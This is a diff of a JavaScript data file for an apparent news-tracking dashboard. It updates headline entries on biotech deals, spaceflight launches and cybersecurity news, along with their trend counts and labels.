@@ -10774,7 +11281,7 @@ window.DATA = {
        33,
        33
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10835,7 +11342,7 @@ window.DATA = {
        34,
        34
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -10896,7 +11403,7 @@ window.DATA = {
        35,
        35
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -10957,7 +11464,7 @@ window.DATA = {
        36,
        36
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -11018,7 +11525,7 @@ window.DATA = {
        37,
        37
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -11079,7 +11586,7 @@ window.DATA = {
        38,
        38
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -11140,7 +11647,7 @@ window.DATA = {
        39,
        39
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -11201,7 +11708,7 @@ window.DATA = {
        40,
        40
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -11262,7 +11769,7 @@ window.DATA = {
        41,
        41
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -11285,6 +11792,62 @@ window.DATA = {
    "accent": "#ec4899",
    "total": 7,
    "items": [
+    {
+     "title": "Innovent, a China biotech heavyweight, to buy startup Puhe Biopharma for $224M",
+     "url": "https://endpoints.news/innovent-a-china-biotech-heavyweight-to-buy-startup-puhe-biopharma-for-224m",
+     "time": "12-21 11:12",
+     "ts": 1797822764,
+     "summary": "One of the main contenders to lead China's biotech industry onto the global stage is acquiring a small drug discovery startup in its home country. Innovent Biologics is spending about 1.5 billion yuan, or roughly ...",
+     "source": "Endpoints News",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "38d17c653ad1",
+     "keywords_zh": [
+      "创新药"
+     ],
+     "event_type": "",
+     "related_assets": [
+      "创新药沪港深ETF天弘"
+     ],
+     "relevance_score": 4,
+     "topic_id": "story:38d17c653ad1",
+     "cluster_size": 1,
+     "sources": [
+      "Endpoints News"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Endpoints News",
+       "title": "Innovent, a China biotech heavyweight, to buy startup Puhe Biopharma for $224M",
+       "url": "https://endpoints.news/innovent-a-china-biotech-heavyweight-to-buy-startup-puhe-biopharma-for-224m"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       1
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
     {
      "title": "10x Genomics Doubles Down on Clinical Collaborations",
      "url": "https://www.genengnews.com/topics/omics/10x-genomics-doubles-down-on-clinical-collaborations",
@@ -11320,11 +11883,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       1
+       1,
+       2
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -11374,11 +11938,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       2
+       2,
+       3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -11435,9 +12000,10 @@ window.DATA = {
        1,
        1,
        1,
-       3
+       3,
+       4
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -11494,9 +12060,10 @@ window.DATA = {
        2,
        2,
        2,
-       4
+       4,
+       5
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -11549,15 +12116,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        1,
-       1,
        3,
        3,
        3,
        3,
        3,
-       5
+       5,
+       6
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -11612,15 +12179,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        2,
-       2,
        4,
        4,
        4,
        4,
        4,
-       6
+       6,
+       7
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -11676,15 +12243,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        3,
-       3,
        5,
        5,
        5,
        5,
        5,
-       7
+       7,
+       8
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -11737,15 +12304,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        4,
-       4,
        6,
        6,
        6,
        6,
        6,
-       8
+       8,
+       9
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -11800,15 +12367,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        5,
-       5,
        7,
        7,
        7,
        7,
        7,
-       9
+       9,
+       10
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -11863,15 +12430,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        6,
-       6,
        8,
        8,
        8,
        8,
        8,
-       10
+       10,
+       11
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -11924,15 +12491,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        7,
-       7,
        9,
        9,
        9,
        9,
        9,
-       11
+       11,
+       12
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -11987,15 +12554,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        8,
-       8,
        10,
        10,
        10,
        10,
        10,
-       12
+       12,
+       13
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -12050,15 +12617,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        9,
-       9,
        11,
        11,
        11,
        11,
        11,
-       13
+       13,
+       14
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -12111,15 +12678,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        10,
-       10,
        12,
        12,
        12,
        12,
        12,
-       14
+       14,
+       15
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -12172,15 +12739,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        12,
-       12,
        14,
        14,
        14,
        14,
        14,
-       15
+       15,
+       16
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -12191,67 +12758,6 @@ window.DATA = {
       ],
       "agenda_layers": [
        "industry"
-      ],
-      "time_windows": 7
-     }
-    },
-    {
-     "title": "Endpoints at JPM: How we're defining the biopharma agenda for 2027",
-     "url": "https://endpoints.news/endpoints-at-jpm-how-were-defining-the-biopharma-agenda-for-2027",
-     "time": "12-18 22:42",
-     "ts": 1797604952,
-     "summary": "This year’s theme for the Endpoints News JPMorgan event is biopharma’s changing balance of power. We’re at a moment when some of the industry’s traditional centers — including large legacy companies as well ...",
-     "source": "Endpoints News",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "83ef1ab87860",
-     "keywords_zh": [
-      "生物医药 / 健康"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:83ef1ab87860",
-     "cluster_size": 1,
-     "sources": [
-      "Endpoints News"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Endpoints News",
-       "title": "Endpoints at JPM: How we're defining the biopharma agenda for 2027",
-       "url": "https://endpoints.news/endpoints-at-jpm-how-were-defining-the-biopharma-agenda-for-2027"
-      }
-     ],
-     "trajectory": {
-      "label": "steady",
-      "points": [
-       14,
-       14,
-       15,
-       15,
-       15,
-       15,
-       15,
-       16
-      ],
-      "observations": 9,
-      "first_seen": 1797647378
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
       ],
       "time_windows": 7
      }
@@ -12299,10 +12805,10 @@ window.DATA = {
        16,
        16,
        16,
-       16,
+       17,
        17
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -12360,10 +12866,10 @@ window.DATA = {
        17,
        17,
        17,
-       17,
+       18,
        18
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -12424,10 +12930,10 @@ window.DATA = {
        18,
        18,
        18,
-       18,
+       19,
        19
       ],
-      "observations": 18,
+      "observations": 19,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -12485,10 +12991,10 @@ window.DATA = {
        19,
        19,
        19,
-       19,
+       20,
        20
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -12546,10 +13052,10 @@ window.DATA = {
        20,
        20,
        20,
-       20,
+       21,
        21
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -12607,10 +13113,10 @@ window.DATA = {
        21,
        21,
        21,
-       21,
+       22,
        22
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -12668,10 +13174,10 @@ window.DATA = {
        22,
        22,
        22,
-       22,
+       23,
        23
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -12729,10 +13235,10 @@ window.DATA = {
        23,
        23,
        23,
-       23,
+       24,
        24
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -12851,11 +13357,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       1,
        1
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -12905,11 +13412,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       2,
        2
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -12959,11 +13467,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       3,
        3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -13013,11 +13522,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       4,
        4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -13067,11 +13577,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       5,
        5
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -13121,12 +13632,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
+       6,
        6
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -13176,13 +13688,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        2,
+       7,
        7
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797759993
      },
      "resonance": {
@@ -13232,14 +13745,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        2,
        3,
+       8,
        8
       ],
-      "observations": 4,
+      "observations": 5,
       "first_seen": 1797743570
      },
      "resonance": {
@@ -13252,60 +13766,6 @@ window.DATA = {
        "media"
       ],
       "time_windows": 4
-     }
-    },
-    {
-     "title": "Starship Flight 16 Scrubs First Attempt due to Ground Side Issue",
-     "url": "https://www.nasaspaceflight.com/2026/12/starship-flight-16-catch-ship-booster",
-     "time": "12-20 12:17",
-     "ts": 1797740269,
-     "summary": "Following the historic catch of Ship 42 on Flight 15, SpaceX is preparing to launch&#8230; The post Starship Flight 16 Scrubs First Attempt due to Ground Side Issue appeared first on NASASpaceFlight.com.",
-     "source": "NASASpaceflight",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "d71417ded003",
-     "keywords_zh": [
-      "航天 / 太空"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:d71417ded003",
-     "cluster_size": 1,
-     "sources": [
-      "NASASpaceflight"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "NASASpaceflight",
-       "title": "Starship Flight 16 Scrubs First Attempt due to Ground Side Issue",
-       "url": "https://www.nasaspaceflight.com/2026/12/starship-flight-16-catch-ship-booster"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       9
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
      }
     },
     {
@@ -13343,73 +13803,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        2,
        4,
        4,
-       10
+       10,
+       9
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 4
-     }
-    },
-    {
-     "title": "Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A",
-     "url": "https://www.nasaspaceflight.com/2026/12/starship-flight-16-pad-2-24-completes-first-tanking-39a",
-     "time": "12-19 14:01",
-     "ts": 1797660082,
-     "summary": "SpaceX has two Super Heavy boosters standing on launch mounts on two coasts, with Starship&#8230; The post Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A appeared first on NASASpaceFlight.com.",
-     "source": "NASASpaceflight",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "f379163d7eae",
-     "keywords_zh": [
-      "航天 / 太空"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:f379163d7eae",
-     "cluster_size": 1,
-     "sources": [
-      "NASASpaceflight"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "NASASpaceflight",
-       "title": "Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A",
-       "url": "https://www.nasaspaceflight.com/2026/12/starship-flight-16-pad-2-24-completes-first-tanking-39a"
-      }
-     ],
-     "trajectory": {
-      "label": "steady",
-      "points": [
-       3,
-       7,
-       9,
-       11
-      ],
-      "observations": 4,
-      "first_seen": 1797686402
      },
      "resonance": {
       "confirmed": false,
@@ -13458,7 +13862,7 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
        4,
@@ -13466,9 +13870,10 @@ window.DATA = {
        7,
        10,
        8,
-       12
+       12,
+       10
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -13518,18 +13923,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       1,
        3,
        5,
        9,
        8,
        11,
        9,
-       13
+       13,
+       11
       ],
-      "observations": 8,
+      "observations": 9,
       "first_seen": 1797657763
      },
      "resonance": {
@@ -13579,18 +13984,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       2,
        4,
        6,
        10,
        9,
        12,
        10,
-       14
+       14,
+       12
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -13623,9 +14028,8 @@ window.DATA = {
      "related_assets": [],
      "relevance_score": 0,
      "topic_id": "topic:01e3ecd56801",
-     "cluster_size": 2,
+     "cluster_size": 1,
      "sources": [
-      "NASASpaceflight",
       "Spaceflight Now"
      ],
      "languages": [
@@ -13639,24 +14043,19 @@ window.DATA = {
        "source": "Spaceflight Now",
        "title": "SpaceX launches Amazon Leo satellites from Florida",
        "url": "https://spaceflightnow.com/2026/12/18/live-coverage-spacex-to-launch-amazon-leo-satellites-from-florida"
-      },
-      {
-       "source": "NASASpaceflight",
-       "title": "Launch Preview: Missions for SatNet, Starlink, and Amazon Leo scheduled during busy launch week",
-       "url": "https://www.nasaspaceflight.com/2026/12/launch-preview-121426"
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       3,
        5,
        7,
        3,
        4,
        6,
        6,
-       15
+       15,
+       13
       ],
       "observations": 24,
       "first_seen": 1794325125
@@ -13670,7 +14069,7 @@ window.DATA = {
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 19
+      "time_windows": 18
      }
     },
     {
@@ -13708,18 +14107,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       8,
        10,
        12,
        11,
        10,
        13,
        11,
-       16
+       16,
+       14
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -13769,18 +14168,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       9,
        11,
        13,
        12,
        11,
        14,
        12,
-       17
+       17,
+       15
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -13830,18 +14229,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       14,
        15,
        15,
        14,
        13,
        15,
        13,
-       18
+       18,
+       16
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -13891,18 +14290,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       15,
        16,
        16,
        15,
        14,
        16,
        14,
-       19
+       19,
+       17
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -13952,18 +14351,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       16,
        17,
        17,
        16,
        15,
        17,
        15,
-       20
+       20,
+       18
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -14013,18 +14412,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       17,
        18,
        18,
        17,
        16,
        18,
        16,
-       21
+       21,
+       19
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -14074,18 +14473,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       18,
        19,
        19,
        18,
        17,
        19,
        17,
-       22
+       22,
+       20
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -14135,18 +14534,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       19,
        20,
        20,
        19,
        18,
        20,
        18,
-       23
+       23,
+       21
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -14159,123 +14558,6 @@ window.DATA = {
        "media"
       ],
       "time_windows": 10
-     }
-    },
-    {
-     "title": "Weather further delays Ariane 6 launch with MetOp-SGB1",
-     "url": "https://www.nasaspaceflight.com/2026/12/ariane-6-metop-sgb1",
-     "time": "12-18 06:29",
-     "ts": 1797546585,
-     "summary": "Arianespace&#8217;s Ariane 6 launch with EUMETSAT&#8217;s MetOp-SGB1 weather satellite has been delayed until at least&#8230; The post Weather further delays Ariane 6 launch with MetOp-SGB1 appeared first on NASASpaceFlight.com.",
-     "source": "NASASpaceflight",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "529e6a5e4ca4",
-     "keywords_zh": [
-      "航天 / 太空"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:529e6a5e4ca4",
-     "cluster_size": 1,
-     "sources": [
-      "NASASpaceflight"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "NASASpaceflight",
-       "title": "Weather further delays Ariane 6 launch with MetOp-SGB1",
-       "url": "https://www.nasaspaceflight.com/2026/12/ariane-6-metop-sgb1"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       20,
-       21,
-       24
-      ],
-      "observations": 3,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 3
-     }
-    },
-    {
-     "title": "Terran R hits major testing and Florida pad milestones ahead of 2027 debut",
-     "url": "https://www.nasaspaceflight.com/2026/12/terran-r-testing-florida-pad-milestones-2027",
-     "time": "12-18 03:47",
-     "ts": 1797536855,
-     "summary": "Relativity Space is closing out 2026 with its first Terran R booster mated in Long&#8230; The post Terran R hits major testing and Florida pad milestones ahead of 2027 debut appeared first on NASASpaceFlight.com.",
-     "source": "NASASpaceflight",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "4561410e61fb",
-     "keywords_zh": [
-      "航天 / 太空"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:4561410e61fb",
-     "cluster_size": 1,
-     "sources": [
-      "NASASpaceflight"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "NASASpaceflight",
-       "title": "Terran R hits major testing and Florida pad milestones ahead of 2027 debut",
-       "url": "https://www.nasaspaceflight.com/2026/12/terran-r-testing-florida-pad-milestones-2027"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       15,
-       21,
-       21,
-       22,
-       22,
-       21,
-       22,
-       25
-      ],
-      "observations": 9,
-      "first_seen": 1797571888
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 8
      }
     },
     {
@@ -14313,18 +14595,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "surge",
       "points": [
-       22,
        23,
        23,
        22,
        19,
        23,
        19,
-       26
+       26,
+       22
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -14374,18 +14656,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "surge",
       "points": [
-       23,
        24,
        24,
        23,
        20,
        24,
        20,
-       27
+       27,
+       23
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -14435,18 +14717,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "surge",
       "points": [
-       24,
        25,
        25,
        24,
        21,
        25,
        21,
-       28
+       28,
+       24
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -14496,18 +14778,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "surge",
       "points": [
-       25,
        26,
        26,
        25,
        22,
        26,
        22,
-       29
+       29,
+       25
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -14557,18 +14839,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "surge",
       "points": [
-       26,
        27,
        27,
        26,
        23,
        27,
        23,
-       30
+       30,
+       26
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -14581,67 +14863,6 @@ window.DATA = {
        "media"
       ],
       "time_windows": 11
-     }
-    },
-    {
-     "title": "ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware",
-     "url": "https://www.nasaspaceflight.com/2026/12/esa-imm26",
-     "time": "12-17 07:45",
-     "ts": 1797464712,
-     "summary": "The European Space Agency (ESA) has received a political mandate to begin developing independent human&#8230; The post ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware appeared first on",
-     "source": "NASASpaceflight",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "1654df1d2bf4",
-     "keywords_zh": [
-      "航天 / 太空"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:1654df1d2bf4",
-     "cluster_size": 1,
-     "sources": [
-      "NASASpaceflight"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "NASASpaceflight",
-       "title": "ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware",
-       "url": "https://www.nasaspaceflight.com/2026/12/esa-imm26"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       24,
-       27,
-       27,
-       28,
-       28,
-       27,
-       28,
-       31
-      ],
-      "observations": 12,
-      "first_seen": 1797477985
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 10
      }
     },
     {
@@ -14679,18 +14900,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "surge",
       "points": [
-       28,
        29,
        29,
        28,
        24,
        29,
        24,
-       32
+       32,
+       27
       ],
-      "observations": 17,
+      "observations": 18,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -14740,18 +14961,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "surge",
       "points": [
-       29,
        30,
        30,
        29,
        25,
        30,
        25,
-       33
+       33,
+       28
       ],
-      "observations": 18,
+      "observations": 19,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -14801,18 +15022,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "surge",
       "points": [
-       30,
        31,
        31,
        30,
        26,
        31,
        26,
-       34
+       34,
+       29
       ],
-      "observations": 18,
+      "observations": 19,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -14862,18 +15083,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "surge",
       "points": [
-       31,
        32,
        32,
        31,
        27,
        32,
        27,
-       35
+       35,
+       30
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -14896,6 +15117,60 @@ window.DATA = {
    "accent": "#ef4444",
    "total": 5,
    "items": [
+    {
+     "title": "Critical Keycloak flaw reportedly exploited to hijack accounts",
+     "url": "https://www.bleepingcomputer.com/news/security/critical-keycloak-flaw-reportedly-exploited-to-hijack-accounts",
+     "time": "12-21 11:53",
+     "ts": 1797825234,
+     "summary": "A critical Keycloak authentication bypass vulnerability is reportedly being exploited in attacks, allowing threat actors to take over user accounts, including administrators' accounts, without knowing their passwords or completing multi-fac",
+     "source": "BleepingComputer",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "a9e05d02eb24",
+     "keywords_zh": [
+      "网络安全"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:a9e05d02eb24",
+     "cluster_size": 1,
+     "sources": [
+      "BleepingComputer"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "BleepingComputer",
+       "title": "Critical Keycloak flaw reportedly exploited to hijack accounts",
+       "url": "https://www.bleepingcomputer.com/news/security/critical-keycloak-flaw-reportedly-exploited-to-hijack-accounts"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       1
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
     {
      "title": "Hacker sentenced for Russian-backed attacks on U.S. energy sector",
      "url": "https://www.bleepingcomputer.com/news/security/hacker-sentenced-for-russian-backed-attacks-on-us-energy-sector",
@@ -14931,11 +15206,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       1
+       1,
+       2
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -14988,9 +15264,10 @@ window.DATA = {
       "label": "steady",
       "points": [
        1,
-       2
+       2,
+       3
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -15046,9 +15323,10 @@ window.DATA = {
        1,
        1,
        2,
-       3
+       3,
+       4
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -15104,9 +15382,10 @@ window.DATA = {
